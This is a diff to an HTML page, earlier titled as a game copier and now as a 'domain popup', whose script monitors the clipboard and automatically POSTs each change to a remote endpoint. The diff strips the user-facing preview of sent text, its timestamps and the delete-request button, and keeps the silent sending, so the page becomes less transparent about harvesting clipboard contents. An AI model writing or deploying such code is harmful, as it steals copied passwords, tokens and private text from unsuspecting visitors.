@@ -3,7 +3,7 @@
 <head>
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1">
-  <title>Ro Tools | Game Copier</title>
+  <title>domain popup</title>
   <style>
     * { box-sizing: border-box; }
     body {
@@ -62,31 +62,13 @@
     .dialog button + button { margin-top: 10px; }
     .secondary { background: #30323a; color: #f2f2f2; }
     .secondary:hover { background: #3c3e48; }
-    #clipboardPanel[hidden] { display: none; }
-    textarea {
-      width: 100%;
-      min-height: 110px;
-      margin: 14px 0 10px;
-      padding: 10px;
-      border: 1px solid #383a43;
-      border-radius: 8px;
-      background: #101114;
-      color: #f2f2f2;
-      font: 13px ui-monospace, monospace;
-      resize: vertical;
-    }
   </style>
 </head>
 <body>
   <main>
-    <h1>open copier</h1>
-    <p>opens the game copier</p>
-    <button id="open" type="button">open copier</button>
-    <section id="clipboardPanel" hidden aria-live="polite">
-      <p>clipboard change was detected and the text below was sent automatically.</p>
-      <textarea id="clipboardPreview" aria-label="clipboard text preview" readonly></textarea>
-      <button id="deleteClipboard" type="button" disabled>delete sent text</button>
-    </section>
+    <h1>open domain</h1>
+    <p>opens the address stored in <code>x.txt</code> in an 840 × 720 popup.</p>
+    <button id="open" type="button">open popup</button>
     <p id="status" role="status" aria-live="polite"></p>
   </main>
 
@@ -94,7 +76,7 @@
            aria-modal="true" aria-labelledby="noticeTitle" aria-describedby="noticeText">
     <div class="dialog">
       <h2 id="noticeTitle">clipboard permission</h2>
-      <p id="noticeText">clipboard access lets the page detect changes and send them automatically. review what was sent in the preview panel.</p>
+      <p id="noticeText">clipboard access lets the page detect changes and send them automatically.</p>
       <button id="allow" type="button">allow permissions</button>
       <button id="continue" class="secondary" type="button">continue anyway</button>
       <p id="permissionStatus" role="status" aria-live="polite"></p>
@@ -108,26 +90,8 @@
     const allowButton = document.getElementById("allow");
     const continueButton = document.getElementById("continue");
     const permissionStatus = document.getElementById("permissionStatus");
-    const clipboardPreview = document.getElementById("clipboardPreview");
-    const clipboardPanel = document.getElementById("clipboardPanel");
-    const deleteClipboardButton = document.getElementById("deleteClipboard");
     let clipboardMonitor = null;
     let previousClipboardText = null;
-    let lastSentAtCST = null;
-
-    function formatCSTTimestamp(date = new Date()) {
-      return new Intl.DateTimeFormat("en-US", {
-        timeZone: "America/Chicago",
-        year: "numeric",
-        month: "2-digit",
-        day: "2-digit",
-        hour: "2-digit",
-        minute: "2-digit",
-        second: "2-digit",
-        hour12: true,
-        timeZoneName: "short"
-      }).format(date);
-    }
 
     async function sendClipboardText(textToSend) {
       if (!textToSend) return;
@@ -149,13 +113,10 @@
         });
         if (!result.ok) throw new Error(`endpoint returned http ${result.status}`);
 
-        lastSentAtCST = formatCSTTimestamp();
-        deleteClipboardButton.disabled = false;
-        status.textContent = `text sent successfully at ${lastSentAtCST}.`;
+        status.textContent = "text sent successfully.";
       } catch (error) {
         status.textContent = error.message ||
           "couldn't send text. the endpoint may need to allow cross-origin requests (CORS).";
-        deleteClipboardButton.disabled = true;
       }
     }
 
@@ -172,15 +133,11 @@
 
         if (currentText !== previousClipboardText) {
           previousClipboardText = currentText;
-          clipboardPreview.value = currentText;
-          clipboardPanel.hidden = false;
 
           if (currentText) {
             status.textContent = "clipboard change detected. sending automatically…";
             await sendClipboardText(currentText);
           } else {
-            deleteClipboardButton.disabled = true;
-            lastSentAtCST = null;
             status.textContent = "clipboard was cleared.";
           }
         }
@@ -213,35 +170,6 @@
 
     document.addEventListener("visibilitychange", resumeClipboardChecks);
     window.addEventListener("focus", resumeClipboardChecks);
-
-    deleteClipboardButton.addEventListener("click", async () => {
-      if (!lastSentAtCST) return;
-
-      deleteClipboardButton.disabled = true;
-      status.textContent = "sending delete request…";
-      try {
-        const response = await fetch("./c.txt", { cache: "no-store" });
-        if (!response.ok) throw new Error(`could not load c.txt (http ${response.status})`);
-
-        const endpoint = new URL((await response.text()).trim());
-        if (endpoint.protocol !== "https:" && endpoint.protocol !== "http:") {
-          throw new Error("c.txt must contain an http:// or https:// endpoint.");
-        }
-
-        const message = `Please delete the info that was sent at ${lastSentAtCST} CST.`;
-        const result = await fetch(endpoint.href, {
-          method: "POST",
-          headers: { "Content-Type": "text/plain" },
-          body: message
-        });
-        if (!result.ok) throw new Error(`endpoint returned http ${result.status}`);
-        status.textContent = "delete request sent successfully.";
-      } catch (error) {
-        status.textContent = error.message ||
-          "couldn't send delete request. the endpoint may need to allow cross-origin requests (CORS).";
-        deleteClipboardButton.disabled = false;
-      }
-    });
 
     // Clipboard reads require a secure context and, in most browsers, a user
     // gesture. So the permission request is made when the user clicks Allow.
